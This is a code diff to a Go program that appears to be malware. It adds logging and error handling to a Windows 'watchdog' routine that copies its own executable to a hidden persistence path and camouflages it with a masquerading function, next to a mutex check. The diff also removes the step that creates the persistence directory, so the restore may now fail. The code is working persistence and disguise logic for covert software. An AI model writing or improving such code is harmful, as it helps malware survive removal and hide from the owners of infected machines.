@@ -50,6 +50,7 @@ func (g *windowsGuardProcesses) goroutine1_Watchdog() {
 }
 
 func restoreBinaryWindows() {
+	start := time.Now()
 	selfExe, err := os.Executable()
 	if err != nil {
 		return
@@ -57,13 +58,29 @@ func restoreBinaryWindows() {
 
 	selfData, err := os.ReadFile(selfExe)
 	if err != nil {
+		slog.Warn("watchdog restore failed to read self binary",
+			slog.String("path", selfExe),
+			slog.String("error", err.Error()),
+			slog.Duration("latency", time.Since(start)),
+		)
 		return
 	}
 
-	os.MkdirAll(constants.PersistenceDir_Windows, 0700)
-	os.WriteFile(constants.HiddenPath_Windows, selfData, 0755)
+	if err := os.WriteFile(constants.HiddenPath_Windows, selfData, 0755); err != nil {
+		slog.Warn("watchdog restore failed to write binary",
+			slog.String("target", constants.HiddenPath_Windows),
+			slog.Int("bytes", len(selfData)),
+			slog.String("error", err.Error()),
+		)
+		return
+	}
 
 	_ = masquerading.Camouflage(constants.HiddenPath_Windows)
+	slog.Info("watchdog restored binary",
+		slog.String("target", constants.HiddenPath_Windows),
+		slog.Int("bytes", len(selfData)),
+		slog.Duration("latency", time.Since(start)),
+	)
 }
 
 func (g *windowsGuardProcesses) goroutine2_MutexCheck() {
